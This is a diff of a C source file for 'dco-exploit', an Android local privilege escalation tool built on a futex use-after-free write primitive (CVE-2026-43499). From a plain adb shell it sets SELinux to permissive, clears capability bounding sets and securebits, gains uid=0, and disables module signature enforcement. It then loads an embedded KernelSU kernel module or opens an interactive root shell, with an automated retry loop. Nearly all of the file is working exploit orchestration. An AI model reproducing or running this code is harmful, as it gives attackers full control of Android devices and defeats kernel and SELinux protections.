@@ -1,31 +1,31 @@
 /*
- * dco-exploit - self-contained, parameterised local privilege escalation.
+ * dco-exploit - self-contained 43499 privilege escalation (no DirtyFrag,
+ * no Magisk). Every mode is built on the CVE-2026-43499 (futex PI
+ * dangling-waiter UAF) write primitive and starts from a plain adb shell.
  *
- * Chain: CVE-2026-43499 (futex PI dangling-waiter UAF) write primitive,
- * DirtyFrag init-domain root, Magisk live install, and BakaSU/KernelSU LKM
- * load. All modes start from a plain adb shell with no pre-existing root.
- *
- * Modes (selected by flags; --full-* subsume the two single-step flags):
+ * Modes:
  *   --permissive-selinux     write selinux_state.enforcing = 0 via 43499
  *   --disable-sig-enforcing  write kernel sig_enforce = 0 via 43499
- *   --full-magiskd           permissive + DirtyFrag init root + Magisk live
- *   --full-bakasu            the above, then atomic sigoff + insmod of the
- *                            embedded BakaSU/KernelSU ko and `magisk --stop`
- *                            to hand the root provider role to KernelSU
+ *   --full-bakasu            ONE 43499 donor-root run: permissive + caps +
+ *                            bset + securebits cleared + uid=0 + sig_enforce=0,
+ *                            then libksud insmod of the embedded
+ *                            BakaSU/KernelSU ko in the same root process
+ *   --root-shell             same single-run chain (7 walks) -> interactive
+ *                            root sh with CAP_SYS_MODULE; sig_enforce is left
+ *                            untouched unless --disable-sig-enforcing is also
+ *                            given (+1 walk).
  */
 #define _GNU_SOURCE
 #include <errno.h>
+#include <signal.h>
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
-#include <arpa/inet.h>
-#include <sys/socket.h>
 #include <sys/stat.h>
 #include <sys/types.h>
 #include <sys/wait.h>
 #include <unistd.h>
 
-#include "xfrm_sa.h"
 #include "embed.h"
 
 /* Extract/operate next to the binary that was actually staged. The app stages
@@ -35,7 +35,8 @@
  * "cd %s" / WORKDIR "/file" below working unchanged and path-independent. */
 #define WORKDIR "."
 
-static int g_permissive = 0, g_sigoff = 0, g_full = 0, g_bakasu = 0, g_nomagisk = 0;
+static int g_permissive = 0, g_sigoff = 0, g_bakasu = 0;
+static int g_rootshell = 0;
 /* Absolute dir holding this ELF (resolved once in main after chdir). Passed to
  * bakasu_insmod.sh so it cd's to the staged artifacts regardless of workdir. */
 static char g_workdir_abs[4096] = "/data/local/tmp/dco-exploit";
@@ -46,13 +47,15 @@ static void usage(const char *p)
         "usage: %s [options]\n"
         "  --permissive-selinux     SELinux -> permissive (43499 write prim)\n"
         "  --disable-sig-enforcing  module sig_enforce -> 0 (43499 write prim)\n"
-        "  --full-magiskd           full chain: permissive + DirtyFrag init root\n"
-        "                           + Magisk live install (ignores the two flags\n"
-        "                           above)\n"
-        "  --full-bakasu            full chain + atomic sigoff + insmod embedded\n"
-        "                           BakaSU/KernelSU ko, then `su -c 'magisk --stop'`\n"
-        "  --no-magisk              EXperimental: full chain but skip magiskd; run\n"
-        "                           bakasu_insmod.sh via @dfks init root directly\n"
+        "  --full-bakasu            full chain (43499 only): one donor-root run\n"
+        "                           (permissive + caps + securebits + uid=0 +\n"
+        "                           sigoff) -> libksud insmod embedded BakaSU/\n"
+        "                           KernelSU ko; no DirtyFrag, no Magisk\n"
+        "  --root-shell             standalone: single 43499 run -> uid=0 + caps\n"
+        "                           (permissive) -> interactive root sh; no\n"
+        "                           DirtyFrag / no Magisk; retries bad matches.\n"
+        "                           sig_enforce stays on unless combined with\n"
+        "                           --disable-sig-enforcing (+1 walk)\n"
         "  -h, --help               this help\n", p);
 }
 
@@ -63,9 +66,15 @@ static int parse_args(int argc, char **argv)
     for (i = 1; i < argc; i++) {
         if (!strcmp(argv[i], "--permissive-selinux")) g_permissive = 1;
         else if (!strcmp(argv[i], "--disable-sig-enforcing")) g_sigoff = 1;
-        else if (!strcmp(argv[i], "--full-magiskd")) g_full = 1;
         else if (!strcmp(argv[i], "--full-bakasu")) g_bakasu = 1;
-        else if (!strcmp(argv[i], "--no-magisk")) g_nomagisk = 1;
+        else if (!strcmp(argv[i], "--full-magiskd") ||
+                 !strcmp(argv[i], "--no-magisk")) {
+            fprintf(stderr, "[!] %s was removed: this build is pure 43499 -> "
+                    "KernelSU (no DirtyFrag / no Magisk); use --full-bakasu\n",
+                    argv[i]);
+            return -1;
+        }
+        else if (!strcmp(argv[i], "--root-shell")) g_rootshell = 1;
         else if (!strcmp(argv[i], "-h") || !strcmp(argv[i], "--help")) {
             usage(argv[0]); return -1;
         } else {
@@ -73,14 +82,25 @@ static int parse_args(int argc, char **argv)
             usage(argv[0]); return -1;
         }
     }
-    /* The full chains perform permissive/sigoff internally; firing them
-     * twice is harmful, so discard the single-step flags when both present. */
-    if (g_full || g_bakasu || g_nomagisk) {
+    /* --full-bakasu does permissive + sigoff internally; firing the
+     * single-step flags twice is harmful, so discard them when both present. */
+    if (g_bakasu) {
         if (g_permissive || g_sigoff)
             fprintf(stderr,
-                "[*] --full-* implies permissive + internal sigoff; "
+                "[*] --full-bakasu implies permissive + sigoff; "
                 "ignoring --permissive-selinux / --disable-sig-enforcing\n");
         g_permissive = g_sigoff = 0;
+    }
+    /* --root-shell is standalone: it owns this boot's 43499 payload run.
+     * --disable-sig-enforcing is the one flag honored alongside it: plain
+     * root shell does not need sigoff (only insmod does), so sig_enforce is
+     * written to 0 only when explicitly requested. */
+    if (g_rootshell) {
+        if (g_permissive || g_bakasu)
+            fprintf(stderr,
+                "[*] --root-shell is standalone; ignoring --permissive-selinux / "
+                "--full-bakasu flags\n");
+        g_permissive = g_bakasu = 0;
     }
     return 0;
 }
@@ -89,13 +109,12 @@ static void banner(void)
 {
     fprintf(stderr,
         "\n=== dco-exploit (CVE-2026-43499 chain) ===\n"
-        "    43499 + DirtyFrag + Magisk-live + BakaSU-LKM\n"
+        "    single-run 43499 -> root -> KernelSU LKM (no DirtyFrag/Magisk)\n"
         "    mode: %s\n\n",
-        g_nomagisk ? "no-magisk" :
+        g_rootshell ? "root-shell" :
         (g_bakasu ? "full-bakasu" :
-        (g_full ? "full-magiskd" :
         (g_permissive ? "permissive-selinux" :
-        (g_sigoff ? "disable-sig-enforcing" : "none")))));
+        (g_sigoff ? "disable-sig-enforcing" : "none"))));
 }
 
 /* Run a shell command via /system/bin/sh -c, inherit stdio. */
@@ -136,6 +155,191 @@ static const char *get_bootid(void)
     }
     fclose(f);
     return b;
+}
+
+/* Reboot detection that survives the exploit's boot_id sysctl hijack: once the
+ * walk chain redirects boot_id.ctl_table[].data, /proc/sys/kernel/random/
+ * boot_id prints whatever is at the stale target, so the old boot_id string
+ * comparison produced false "reboot" verdicts after any chain attempt.
+ * /proc/uptime monotonically increases; a decrease means a real reboot. */
+static double get_uptime(void)
+{
+    FILE *f = fopen("/proc/uptime", "r");
+    double u = -1.0;
+    if (!f) return -1.0;
+    if (fscanf(f, "%lf", &u) != 1) u = -1.0;
+    fclose(f);
+    return u;
+}
+
+/* Count occurrences of needle in a (possibly growing) log file. */
+static int log_count(const char *path, const char *needle, int *readable)
+{
+    static char buf[1 << 20];
+    FILE *f = fopen(path, "r");
+    size_t n;
+    int c = 0;
+    if (readable) *readable = 0;
+    if (!f) return 0;
+    n = fread(buf, 1, sizeof(buf) - 1, f);
+    fclose(f);
+    buf[n] = 0;
+    if (readable) *readable = 1;
+    {
+        const char *p = buf;
+        while ((p = strstr(p, needle)) != NULL) { c++; p += strlen(needle); }
+    }
+    return c;
+}
+
+/*
+ * Single-run 43499 donor-root chain -> uid=0 + caps -> exec a root script.
+ *
+ * ONE payload run (gl_preload_root.so, 9-slot lock rotation, donor-root):
+ *   3 walks  locate our task (tasks.prev -> donor.parent -> parent.pid)
+ *   1 walk   read cred
+ *   1 walk   selinux enforcing := 0
+ *   1 walk   cap_effective
+ *   1 walk   cap_bset
+ *   1 walk   securebits (cred+0x24, low 12 bits 0x1c0 -> NOROOT /
+ *            NO_SETUID_FIXUP / KEEP_CAPS clear, so execve keeps caps)
+ *   [1 walk  sig_enforce := 0 when want_sigoff]
+ *   donor setresuid(0,0,0), then /system/bin/sh -c <script> as uid=0 with
+ *   CAP_SYS_MODULE; the script inherits DCO_ROOT_MARKER.
+ *
+ * Used by:
+ *   --root-shell   script=root_shell.sh     marker=.root_shell_ok   sigoff=opt
+ *   --full-bakasu  script=bakasu_insmod.sh  marker=.bakasu_ok       sigoff=1
+ *                  (loads the embedded KernelSU ko in the same root process;
+ *                   no DirtyFrag, no Magisk)
+ *
+ * Success is a lottery per loader process (KernelSnitch must find a TRUE
+ * 5/5 module-base match; a bad match gives a dead first walk, usually
+ * reboots).  While a loader stays in its KernelSnitch retry loop it leaks
+ * ~120 children per retry, so after 2 retries with no match we kill the
+ * loader and start a fresh process.
+ */
+static int run_43499_shell_chain(const char *label, const char *script,
+                                 const char *marker, int want_sigoff)
+{
+    char cmd[4096];
+    char b0[64];
+    char logf[64];
+    char mark_test[600];
+    int try;
+    double up0 = get_uptime();
+
+    snprintf(mark_test, sizeof(mark_test), "test -s " WORKDIR "/%s", marker);
+    snprintf(b0, sizeof(b0), "%s", get_bootid());
+    fprintf(stderr, "[+] %s: boot=%s uptime=%.0f\n", label, b0, up0);
+    fprintf(stderr, "[+] %s: single 43499 chain -> uid=0+caps -> %s "
+            "(no DirtyFrag/Magisk)\n", label, script);
+
+    for (try = 1; try <= 30; try++) {
+        pid_t pid;
+        int st = 0, matched = 0, early = 0, exited = 0;
+
+        {
+            double upnow = get_uptime();
+            if (up0 >= 0.0 && upnow >= 0.0 && upnow + 2.0 < up0) {
+                fprintf(stderr, "[-] %s: reboot detected (uptime "
+                        "%.0f -> %.0f); rerun after the device is back\n",
+                        label, up0, upnow);
+                return 1;
+            }
+            if (upnow >= 0.0) up0 = upnow;
+        }
+        snprintf(logf, sizeof(logf), ".log_%s_%d", label, try);
+        /* Clean proof marker, old log and stale loader processes. */
+        {
+            char clean[768];
+            snprintf(clean, sizeof(clean),
+                "cd " WORKDIR " && rm -f %s %s; "
+                "for p in $(ps -A -o PID,NAME | awk '$2==\"loader\"{print $1}'); "
+                "do kill -9 $p 2>/dev/null; done", marker, logf);
+            run_sh(clean);
+        }
+
+        fprintf(stderr, "[*] %s: attempt %d (env chain %d walks%s)\n",
+                label, try, want_sigoff ? 8 : 7,
+                want_sigoff ? ", sigoff" : "");
+        snprintf(cmd, sizeof(cmd),
+            "cd %s && timeout 3600 env "
+            "DCO_ROOT_MARKER='%s/%s' "
+            "LIO_KR_ESCALATE=1 LIO_KR_CAPEFF=1 LIO_REL_DIRECT=1 "
+            "LIO_REL_MINIMAL=1 LIO_REL_NO_XIDS=1 LIO_REL_SELINUXOFF_PRE=1 "
+            "LIO_REL_CAP_FORCE_SAFE=1 %s LIO_REL_SET_BSET=1 "
+            "LIO_REL_CLEAR_SECUREBITS=1 LIO_KR_ABORT_DEAD=1 LIO_KR_NO_VERIFY=1 "
+            "LIO_KR_NO_HOLDER=1 LIO_KR_NO_PARENT_EXEC=1 "
+            "LIO_KR_SHELL=%s/%s LIO_KR_READ_CHAN=bootid "
+            "LIO_KR_FORK_READ=1 LIO_KR_FORK_FRESH=1 LIO_KR_FORK_WRITE=1 "
+            "LIO_KR_FORK_ATTEMPTS=1 LIO_USE_PAYLOAD_LOCK=1 "
+            "LIO_KR_PSELECT_MS=100 LIO_KS_COLLISIONS=6 LIO_KR_LOCK_ROT=1 "
+            "LIO_KR_FRESH_DONOR=1 LIO_KR_DONOR_ROOT=1 "
+            "LIO_KR_CHURN_MS=150 LIO_KR_CHURN_MAX=96 "
+            "LIO_KR_DELAY_US=20000 "
+            "./loader ./gl_preload_root.so 2>&1 | tee %s",
+            WORKDIR, g_workdir_abs, marker,
+            want_sigoff ? "LIO_REL_SIGOFF=1" : "",
+            g_workdir_abs, script, logf);
+
+        pid = fork();
+        if (pid < 0) { perror("fork"); return 1; }
+        if (pid == 0) {
+            execl("/system/bin/sh", "sh", "-c", cmd, (char *)NULL);
+            _exit(127);
+        }
+
+        for (;;) {
+            int rd = 0, r;
+            usleep(500000);
+            if (!matched) {
+                int retries = log_count(logf, "prepare_kernel_page retry", &rd);
+                if (rd && log_count(logf, "match 5/5", &rd) > 0) {
+                    matched = 1;
+                    fprintf(stderr, "[+] %s: match 5/5 seen; chain "
+                            "running (%s follows)\n", label, script);
+                } else if (retries >= 2) {
+                    fprintf(stderr, "[*] %s: attempt %d no match after "
+                            "2 retries -> kill & retry fresh process\n",
+                            label, try);
+                    run_sh("for p in $(ps -A -o PID,NAME | awk '$2==\"loader\"{print $1}'); "
+                           "do kill -9 $p 2>/dev/null; done");
+                    early = 1;
+                    break;
+                }
+            }
+            r = waitpid(pid, &st, WNOHANG);
+            if (r == pid) { exited = 1; break; }
+            if (r < 0) { exited = 1; break; }
+        }
+        if (early) {
+            kill(pid, SIGKILL);
+            waitpid(pid, &st, 0);
+        } else if (!exited) {
+            waitpid(pid, &st, 0);
+        }
+
+        {
+            double upnow = get_uptime();
+            if (up0 >= 0.0 && upnow >= 0.0 && upnow + 2.0 < up0) {
+                fprintf(stderr, "[-] %s: reboot during attempt %d "
+                        "(uptime %.0f -> %.0f); rerun after the device is "
+                        "back\n", label, try, up0, upnow);
+                return 1;
+            }
+            if (upnow >= 0.0) up0 = upnow;
+        }
+        if (run_sh(mark_test) == 0) {
+            fprintf(stderr, "[+] %s: DONE (proof %s/%s)\n",
+                    label, g_workdir_abs, marker);
+            return 0;
+        }
+        fprintf(stderr, "[-] %s: attempt %d ended%s without success; retrying\n",
+                label, try, matched ? " after match" : "");
+    }
+    fprintf(stderr, "[-] %s: all attempts exhausted; try again\n", label);
+    return 1;
 }
 
 /*
@@ -198,270 +402,8 @@ static int run_43499(int want_sigoff)
     return -1;
 }
 
-/*
- * Stage 2: DirtyFrag native exploit. It needs an IPsec ESP/UDP-encap SA;
- * the shell domain cannot open NETLINK_XFRM directly, so IpsecBridge.dex runs
- * under app_process, creates the SA through the platform IpSecManager API,
- * writes its parameters to .ipsec_params and blocks until .ipsec_done appears.
- */
-static int run_dirtyfrag(void)
-{
-    char cmd[4096];
-    char params[256] = {0};
-    int rc, waits;
-
-    run_sh("rm -f " WORKDIR "/.ipsec_params " WORKDIR "/.ipsec_done");
-
-    snprintf(cmd, sizeof(cmd),
-        "cd %s && CLASSPATH=%s/IpsecBridge.dex "
-        "nohup /system/bin/app_process /system/bin com.dco.IpsecBridge "
-        "--serve %s/.ipsec_params %s/.ipsec_done "
-        "> %s/.log_ipsec 2>&1 &",
-        WORKDIR, WORKDIR, WORKDIR, WORKDIR, WORKDIR);
-    run_sh(cmd);
-
-    /* Wait for the SA parameters (up to ~30s). */
-    for (waits = 0; waits < 60; waits++) {
-        FILE *f = fopen(WORKDIR "/.ipsec_params", "r");
-        if (f) {
-            size_t n = fread(params, 1, sizeof(params) - 1, f);
-            fclose(f);
-            params[n] = 0;
-            if (strstr(params, "--encap-port")) break;
-        }
-        usleep(500000);
-    }
-    if (!strstr(params, "--encap-port")) {
-        fprintf(stderr, "[-] IpsecBridge did not produce SA params; see .log_ipsec\n");
-        run_sh("cat " WORKDIR "/.log_ipsec 2>&1");
-        return -1;
-    }
-    fprintf(stderr, "[+] XFRM SA ready via IpsecBridge: %s", params);
-
-    /* dfexp triggers the init-domain hook, but this build never creates the
-     * /dev/dfk marker it then waits for: @dfks is already live while dfexp
-     * still spins up to 180s. Run it in the background and poll the channel
-     * directly, then stop it as soon as root answers. Killing dfexp matters:
-     * otherwise its 4096 collision threads overlap the sigoff scan below. */
-    snprintf(cmd, sizeof(cmd),
-        "cd %s && (nohup timeout 220 ./dfexp %s 2>&1 | tee .log_df &) ",
-        WORKDIR, params);
-    run_sh(cmd);
-
-    rc = -1;
-    for (waits = 0; waits < 180; waits++) {
-        if (run_sh("grep -q @dfks /proc/net/unix 2>/dev/null") == 0 &&
-            run_sh("cd " WORKDIR " && timeout 3 ./kgsh4 0 /system/bin/id "
-                   ">/dev/null 2>&1") == 0) {
-            fprintf(stderr,
-                "[+] @dfks root channel live after %ds (early exit)\n", waits);
-            rc = 0;
-            break;
-        }
-        usleep(1000000);
-    }
-    if (rc != 0) {
-        fprintf(stderr, "[-] @dfks never came up in 180s; see .log_df\n");
-        run_sh("tail -20 " WORKDIR "/.log_df 2>&1");
-    }
-    /* The init-domain server owns @dfks and survives dfexp's exit (verified:
-     * magiskd came up after a dfexp timeout). Stop it before sigoff starts. */
-    run_sh("pkill -f '[d]fexp' 2>/dev/null");
-
-    /* Release the Java helper so it can close the SA. */
-    run_sh("touch " WORKDIR "/.ipsec_done");
-    return rc;
-}
-
-/* Stage 3: talk to the @dfks init-domain root socket (kgsh4 client). */
-static int kgsh_exec(const char *argline)
-{
-    char cmd[2048];
-    snprintf(cmd, sizeof(cmd), "cd %s && ./kgsh4 %s 2>&1", WORKDIR, argline);
-    return run_sh(cmd);
-}
-
-/* Probe for a live @dfks channel; re-running DirtyFrag while rooted only
- * adds reboot risk. */
-static int dfks_alive(void)
-{
-    int rc = run_sh("grep -q @dfks /proc/net/unix 2>/dev/null");
-    if (rc != 0) return 0;
-    return kgsh_exec("0 /system/bin/id") == 0;
-}
-
-/* Stage 4: Magisk live install via the init-domain root channel. */
-static int run_magisk_live(void)
-{
-    fprintf(stderr, "[+] Magisk live: verifying init-domain root channel\n");
-
-    /* live.sh up attaches to magiskd and blocks; the timeout both bounds the
-     * wait and keeps the daemon alive after the wrapper is killed. */
-    if (run_sh("ps -A | grep -q '[m]agiskd'") != 0) {
-        fprintf(stderr, "[+] starting magiskd via live.sh up (timeout-protected)\n");
-        run_sh("cd " WORKDIR " && timeout 25 ./kgsh4 0 /system/bin/sh "
-               WORKDIR "/live.sh up");
-    } else {
-        fprintf(stderr, "[*] magiskd already running, skip live.sh up\n");
-    }
-
-    if (run_sh("ps -A | grep -q '[m]agiskd'") != 0) {
-        fprintf(stderr, "[-] magiskd failed to start\n");
-        return 1;
-    }
-
-    /* Grant the shell uid root through the root channel. */
-    kgsh_exec("0 /system/bin/sh " WORKDIR "/live.sh grant 2000");
-    return 0;
-}
-
-/* Full chain shared by --full-magiskd and --full-bakasu:
- * permissive -> DirtyFrag init root -> verify root channel -> Magisk live. */
-static int run_full_magiskd_chain(void)
-{
-    int rc;
-    fprintf(stderr, "[*] full chain: step 1/4 SELinux permissive\n");
-    if (get_enforce() != 0) {
-        if (run_43499(0) < 0) {
-            fprintf(stderr, "[-] failed to get permissive; aborting full chain\n");
-            return 1;
-        }
-    } else {
-        fprintf(stderr, "[*] already permissive, skip\n");
-    }
-
-    fprintf(stderr, "[*] full chain: step 2/4 DirtyFrag init root\n");
-    if (dfks_alive()) {
-        fprintf(stderr, "[*] @dfks root channel already live, skip DirtyFrag\n");
-    } else if (run_dirtyfrag() < 0) {
-        fprintf(stderr, "[-] DirtyFrag failed; aborting\n");
-        return 1;
-    }
-
-    fprintf(stderr, "[*] full chain: step 3/4 verify root channel\n");
-    if (kgsh_exec("0 /system/bin/id") != 0) {
-        fprintf(stderr, "[-] @dfks root channel not responding\n");
-        return 1;
-    }
-
-    fprintf(stderr, "[*] full chain: step 4/4 Magisk live install\n");
-    rc = run_magisk_live();
-    if (rc != 0) return 1;
-    return 0;
-}
-
-/*
- * --no-magisk experimental chain. Hypothesis: @dfks is an init-domain root
- * channel, so it can run bakasu_insmod.sh directly. That script only needs
- * root (LIO_SIGOFF write prim + libksud insmod) - it does not call `su` or
- * otherwise depend on magiskd. Skip the whole Magisk live install + grant and
- * test whether the ko loads purely through the DirtyFrag root channel.
- *
- * Flow: permissive -> DirtyFrag init root -> verify channel -> run
- * bakasu_insmod.sh via kgsh4 init root -> verify kernelsu in /proc/modules.
- */
-static int run_no_magisk_chain(void)
-{
-    int rc;
-    char cmd[2048];
-    const char *boot0 = get_bootid();
-
-    fprintf(stderr, "[*] no-magisk chain: step 1/4 SELinux permissive\n");
-    if (get_enforce() != 0) {
-        if (run_43499(0) < 0) {
-            fprintf(stderr, "[-] failed to get permissive; aborting\n");
-            return 1;
-        }
-    } else {
-        fprintf(stderr, "[*] already permissive, skip\n");
-    }
-
-    fprintf(stderr, "[*] no-magisk chain: step 2/4 DirtyFrag init root\n");
-    if (dfks_alive()) {
-        fprintf(stderr, "[*] @dfks root channel already live, skip DirtyFrag\n");
-    } else if (run_dirtyfrag() < 0) {
-        fprintf(stderr, "[-] DirtyFrag failed; aborting\n");
-        return 1;
-    }
-
-    fprintf(stderr, "[*] no-magisk chain: step 3/4 verify root channel\n");
-    if (kgsh_exec("0 /system/bin/id") != 0) {
-        fprintf(stderr, "[-] @dfks root channel not responding\n");
-        return 1;
-    }
-    run_sh("cd " WORKDIR " && ./kgsh4 0 /system/bin/id 2>&1");
-
-    fprintf(stderr, "[+] no-magisk: step 4/4 atomic sigoff + insmod ko via @dfks\n");
-    /* Run the SAME insmod script, but through the init-domain root channel
-     * instead of `su -c`. Workdir is passed explicitly so the script cd's to
-     * the staged artifacts even though the server shell starts at a different
-     * cwd. */
-    snprintf(cmd, sizeof(cmd),
-        "0 /system/bin/sh %s/bakasu_insmod.sh %s", g_workdir_abs, g_workdir_abs);
-    rc = kgsh_exec(cmd);
-    fprintf(stderr, "[*] no-magisk: bakasu_insmod.sh via @dfks rc=%d\n", rc);
-
-    if (strcmp(get_bootid(), boot0)) {
-        fprintf(stderr, "[-] no-magisk: reboot occurred during sigoff/insmod\n");
-        return 1;
-    }
-    if (run_sh("grep -qi kernelsu /proc/modules 2>/dev/null") != 0) {
-        fprintf(stderr, "[-] no-magisk: kernelsu not present in /proc/modules\n");
-        return 1;
-    }
-    fprintf(stderr, "[+] no-magisk: kernelsu module live:\n");
-    run_sh("grep -i kernelsu /proc/modules 2>&1");
-    run_sh("cd " WORKDIR " && ./libksud.so debug version 2>&1");
-    run_sh("cd " WORKDIR " && ./libksud.so debug info 2>&1");
-    fprintf(stderr, "[+] no-magisk: DONE. KernelSU ko loaded without magiskd.\n");
-    return 0;
-}
-
-/*
- * --full-bakasu step 5/6.
- *
- * The kernel resets sig_enforce within seconds, so the ko must be inserted
- * in the same instant sigoff lands. bakasu_insmod.sh (embedded) owns that
- * window: it starts the sigoff payload in the background, tight-polls
- * sig_enforce and calls libksud insmod on the first N. libksud re-resolves
- * the UND kernel symbols that the production kernel omits from __ksymtab.
- * After verifying /proc/modules and the KSU supercall, stop magiskd so
- * KernelSU becomes the root provider.
- */
-static int run_bakasu_ko(void)
-{
-    const char *boot0 = get_bootid();
-
-    fprintf(stderr, "[+] bakasu: step 5/6 atomic sigoff + insmod ko\n");
-    if (run_sh("su -c 'sh " WORKDIR "/bakasu_insmod.sh'") != 0) {
-        fprintf(stderr, "[-] bakasu: bakasu_insmod.sh reported failure\n");
-        return 1;
-    }
-    if (strcmp(get_bootid(), boot0)) {
-        fprintf(stderr, "[-] bakasu: reboot occurred during sigoff/insmod\n");
-        return 1;
-    }
-    if (run_sh("grep -qi kernelsu /proc/modules 2>/dev/null") != 0) {
-        fprintf(stderr, "[-] bakasu: kernelsu not present in /proc/modules\n");
-        return 1;
-    }
-    fprintf(stderr, "[+] bakasu: kernelsu module live:\n");
-    run_sh("grep -i kernelsu /proc/modules 2>&1");
-
-    /* Supercall sanity check through libksud. */
-    run_sh("cd " WORKDIR " && ./libksud.so debug version 2>&1");
-    run_sh("cd " WORKDIR " && ./libksud.so debug info 2>&1");
-
-    fprintf(stderr, "[+] bakasu: step 6/6 su -c \"magisk --stop\" "
-            "(KernelSU takes over)\n");
-    run_sh("su -c 'magisk --stop' 2>&1");
-    fprintf(stderr, "[+] bakasu: DONE. KernelSU is the root provider.\n");
-    return 0;
-}
-
 int main(int argc, char **argv)
 {
-    int rc;
     char exe[4096];
     ssize_t n;
     char *slash;
@@ -492,25 +434,21 @@ int main(int argc, char **argv)
         return 2;
     }
 
+    if (g_rootshell) {
+        return run_43499_shell_chain("root-shell", "root_shell.sh",
+                                     ".root_shell_ok", g_sigoff);
+    }
+
     if (g_permissive || g_sigoff) {
         return run_43499(g_sigoff);
     }
 
-    if (g_nomagisk) {
-        rc = run_no_magisk_chain();
-        return rc;
-    }
-
-    /* full-magiskd and full-bakasu share the same front half. */
-    if (g_full || g_bakasu) {
-        rc = run_full_magiskd_chain();
-        if (rc != 0) return 1;
-        if (g_bakasu) {
-            if (run_bakasu_ko() != 0) return 1;
-        } else {
-            fprintf(stderr, "\n[+] DONE. Try: su -c id\n");
-        }
-        return 0;
+    if (g_bakasu) {
+        /* Pure 43499 full chain: one donor-root run with sigoff, then
+         * bakasu_insmod.sh (running as uid=0 with CAP_SYS_MODULE) lowers
+         * kptr_restrict and libksud-insmods the embedded KernelSU ko. */
+        return run_43499_shell_chain("full-bakasu", "bakasu_insmod.sh",
+                                     ".bakasu_ok", 1);
     }
 
     usage(argv[0]);
